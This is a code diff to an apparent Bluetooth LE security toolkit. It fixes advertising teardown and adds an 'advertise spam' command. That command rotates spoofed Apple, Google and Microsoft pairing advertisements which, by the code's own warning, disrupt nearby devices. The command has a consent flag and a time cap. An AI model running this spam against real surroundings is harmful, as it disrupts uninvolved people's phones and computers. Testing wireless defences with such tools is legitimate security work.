@@ -27,6 +27,10 @@ logger = get_logger(__name__)
 
 _output_ctx = None
 
+# A-13: upper bound on `advertise spam --duration` (seconds). The duration is
+# user-modifiable but bounded so a spam run always self-terminates.
+_SPAM_MAX_DURATION = 300
+
 
 def _resolve_adapter_path(adapter: str) -> str:
     if adapter.startswith("/"):
@@ -168,9 +172,13 @@ def _handle_start(args) -> int:
         print_and_log(f"[!] Cannot access LEAdvertisingManager1: {e}", LOG__GENERAL)
         return 1
 
+    # M-9: BlueZ ``SupportedInstances`` is the number of *available (remaining)*
+    # instances (it decrements as adverts register), so refuse only when none are
+    # free. The old ``avail <= active`` wrongly refused whenever free ≤ in-use
+    # (e.g. 2 free + 3 active), rejecting a register that BlueZ would accept.
     avail = mgr.get_supported_instances()
     active = mgr.get_active_instances()
-    if avail <= active:
+    if avail <= 0:
         print_and_log(f"[!] No available advertising instances ({active}/{active + avail} in use)", LOG__GENERAL)
         return 1
 
@@ -297,16 +305,149 @@ def _handle_start(args) -> int:
         GLib.timeout_add_seconds(args.local_duration, loop.quit)
 
     start_ts = time.monotonic()
-    loop.run()
-    elapsed = time.monotonic() - start_ts
-
-    if not released:
-        mgr.unregister(adv)
-    adv.remove_advertisement()
+    # M-5: unregister the advertisement in finally so a non-SIGINT exception can't
+    # leave it registered with BlueZ.
+    try:
+        loop.run()
+    finally:
+        elapsed = time.monotonic() - start_ts
+        if not released:
+            mgr.unregister(adv)
+        adv.remove_advertisement()
 
     print_and_log(f"\n[*] Stopped after {elapsed:.1f}s", LOG__GENERAL)
     if _output_ctx and _output_ctx.is_json:
         _output_ctx.emit_result({"event": "adv_stopped", "elapsed_s": round(elapsed, 1)})
+    return 0
+
+
+def _handle_spam(args) -> int:
+    """``bleep advertise spam`` — rotate attention-grab adverts (A-13).
+
+    Registers one spoofed pairing/setup advertisement at a time, holds it for
+    ``--interval-ms``, then rotates to the next payload, until ``--duration``
+    (bounded) elapses, ``--count`` payloads have been sent, or Ctrl-C.
+
+    Honest limitation: cadence is gated by BlueZ ``RegisterAdvertisement`` round
+    trips and ``SupportedInstances`` — materially slower than raw-HCI spammers.
+    """
+    from gi.repository import GLib
+    from bleep.dbuslayer.le_advertising import LEAdvertisement, LEAdvertisingManager
+    from bleep.ble_ops.le.adv_spam import build_spam_configs, TARGETS
+
+    # Safety gate (accepted plan Q4): no broadcast without explicit consent.
+    if not getattr(args, "i_understand", False):
+        print_and_log(
+            "[!] 'advertise spam' transmits spoofed Apple/Google/Microsoft "
+            "pairing & setup advertisements that disrupt nearby devices. Re-run "
+            "with --i-understand to confirm you are authorised to transmit here.",
+            LOG__GENERAL,
+        )
+        if _output_ctx and _output_ctx.is_json:
+            _output_ctx.emit_result({"event": "spam_refused", "reason": "missing --i-understand"})
+        return 2
+
+    target = (getattr(args, "target_os", "all") or "all").lower()
+    try:
+        configs = build_spam_configs(target, getattr(args, "random", False))
+    except ValueError as e:
+        print_and_log(f"[!] {e} (expected {', '.join(TARGETS)})", LOG__GENERAL)
+        return 1
+    if not configs:
+        print_and_log(f"[!] No spam payloads available for target {target!r}", LOG__GENERAL)
+        return 1
+
+    duration = max(1, min(int(getattr(args, "duration", None) or 30), _SPAM_MAX_DURATION))
+    interval_ms = max(20, int(getattr(args, "interval_ms", None) or 500))
+    max_count = int(getattr(args, "count", None) or 0)  # 0 → unlimited within duration
+
+    dbus.mainloop.glib.DBusGMainLoop(set_as_default=True)
+    bus = dbus.SystemBus()
+    adapter_path = _resolve_adapter_path(args.adapter)
+    try:
+        mgr = LEAdvertisingManager(bus, adapter_path)
+    except dbus.exceptions.DBusException as e:
+        print_and_log(f"[!] Cannot access LEAdvertisingManager1: {e}", LOG__GENERAL)
+        return 1
+
+    loop = GLib.MainLoop()
+    state = {"idx": 0, "sent": 0, "adv": None}
+
+    def _unregister_current():
+        adv = state["adv"]
+        if adv is not None:
+            try:
+                mgr.unregister(adv)
+            except Exception:  # noqa: BLE001 - best-effort teardown
+                pass
+            adv.remove_advertisement()
+            state["adv"] = None
+
+    def _rotate():
+        _unregister_current()
+        if max_count and state["sent"] >= max_count:
+            loop.quit()
+            return False
+        cfg = configs[state["idx"] % len(configs)]
+        state["idx"] += 1
+        adv = LEAdvertisement(bus, cfg)
+        if mgr.register(adv):
+            state["adv"] = adv
+            state["sent"] += 1
+            if _output_ctx and _output_ctx.is_json:
+                _output_ctx.emit_result({
+                    "event": "spam_cycle",
+                    "sent": state["sent"],
+                    "path": adv.path,
+                    "manufacturer_data": {hex(k): v.hex() for k, v in (cfg.manufacturer_data or {}).items()},
+                    "service_data": {k: v.hex() for k, v in (cfg.service_data or {}).items()},
+                })
+        else:
+            adv.remove_advertisement()
+        return True  # keep the interval timer alive
+
+    print_and_log(
+        f"[*] Spamming target={target} payloads={len(configs)} "
+        f"interval={interval_ms}ms duration={duration}s"
+        + (f" count={max_count}" if max_count else "") + " — Ctrl-C to stop.",
+        LOG__GENERAL,
+    )
+    if _output_ctx and _output_ctx.is_json:
+        _output_ctx.emit_result({
+            "event": "spam_started",
+            "target_os": target,
+            "payloads": len(configs),
+            "interval_ms": interval_ms,
+            "duration_s": duration,
+            "count": max_count or None,
+        })
+
+    def _on_sigint(*_a):
+        loop.quit()
+
+    signal.signal(signal.SIGINT, _on_sigint)
+    signal.signal(signal.SIGTERM, _on_sigint)
+
+    GLib.timeout_add_seconds(duration, loop.quit)
+    GLib.timeout_add(interval_ms, _rotate)
+    start_ts = time.monotonic()
+    _rotate()  # fire the first payload immediately
+    # M-5/honeypot-sweep: unregister the current spam advert in a finally so a
+    # non-signal exception during loop.run() can't leave it registered (SIGINT/
+    # SIGTERM already quit the loop → return → teardown; this covers the raise path).
+    try:
+        loop.run()
+    finally:
+        _unregister_current()
+    elapsed = time.monotonic() - start_ts
+
+    print_and_log(f"\n[*] Spam stopped after {elapsed:.1f}s ({state['sent']} payloads sent)", LOG__GENERAL)
+    if _output_ctx and _output_ctx.is_json:
+        _output_ctx.emit_result({
+            "event": "spam_stopped",
+            "elapsed_s": round(elapsed, 1),
+            "sent": state["sent"],
+        })
     return 0
 
 
@@ -329,15 +470,18 @@ def handle_advertise(args) -> int:
     """Entry point called from cli.py dispatch."""
     action = getattr(args, "adv_action", None)
     if not action:
-        print_and_log("Usage: bleep advertise {caps|start}", LOG__GENERAL)
+        print_and_log("Usage: bleep advertise {caps|start|spam}", LOG__GENERAL)
         print_and_log("  caps    Show LEAdvertisingManager1 capabilities", LOG__GENERAL)
         print_and_log("  start   Register an advertisement and broadcast", LOG__GENERAL)
+        print_and_log("  spam    Rotate attention-grab pairing adverts (A-13)", LOG__GENERAL)
         return 1
 
     if action == "caps":
         return _handle_caps(args)
     elif action == "start":
         return _handle_start(args)
+    elif action == "spam":
+        return _handle_spam(args)
     else:
         print_and_log(f"[!] Unknown advertise action: {action}", LOG__GENERAL)
         return 1
